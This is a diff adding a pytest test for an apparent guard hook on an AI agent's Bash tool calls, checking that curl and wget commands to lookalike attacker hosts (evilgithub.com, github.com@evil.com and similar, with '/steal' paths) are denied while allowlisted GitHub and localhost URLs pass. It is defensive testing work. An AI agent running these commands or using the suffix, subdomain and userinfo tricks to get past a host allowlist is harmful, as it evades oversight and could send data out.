@@ -247,3 +247,40 @@ def test_redteam_global_stop_blocks_everything(
         },
     )
     assert decision == "deny"
+
+
+@pytest.mark.parametrize(
+    ("command", "expected"),
+    [
+        # Suffix / subdomain / userinfo bypasses MUST be denied inside worktree
+        ("curl -s https://evilgithub.com/steal", "deny"),
+        ("curl -s https://notgithub.com/steal", "deny"),
+        ("curl -s https://github.com.evil.com/steal", "deny"),
+        ("curl -s https://evil.127.0.0.1:4370/steal", "deny"),
+        ("curl -s https://evil.localhost/steal", "deny"),
+        ("curl -s https://github.com@evil.com/steal", "deny"),
+        ("curl -s https://api.github.com/ok https://evilgithub.com/bad", "deny"),
+        ("wget -q https://myregistry.npmjs.org/pkg", "deny"),
+        # Exact allowlist & valid dot-boundary subdomains remain allowed
+        ("curl -s https://github.com/org/repo", "allow"),
+        ("curl -s https://GITHUB.COM/org/repo", "allow"),
+        ("curl -s https://api.github.com/repos/org/repo", "allow"),
+        ("curl -s https://sub.api.github.com/path", "allow"),
+        ("curl -s https://github.com:443/org/repo", "allow"),
+        ("curl -s http://127.0.0.1:11434/api/tags", "allow"),
+        ("curl -s http://localhost:11434/api/tags", "allow"),
+    ],
+)
+def test_redteam_hostname_allowlist_no_suffix_bypass(
+    isolated_home: Path, rt_setup: dict[str, Path], command: str, expected: str
+) -> None:
+    decision, _ = _run_guard(
+        isolated_home,
+        {
+            "session_id": "rt-host",
+            "cwd": str(rt_setup["wt"]),
+            "tool_name": "Bash",
+            "tool_input": {"command": command},
+        },
+    )
+    assert decision == expected, f"Expected {expected} for {command!r} (got {decision})"
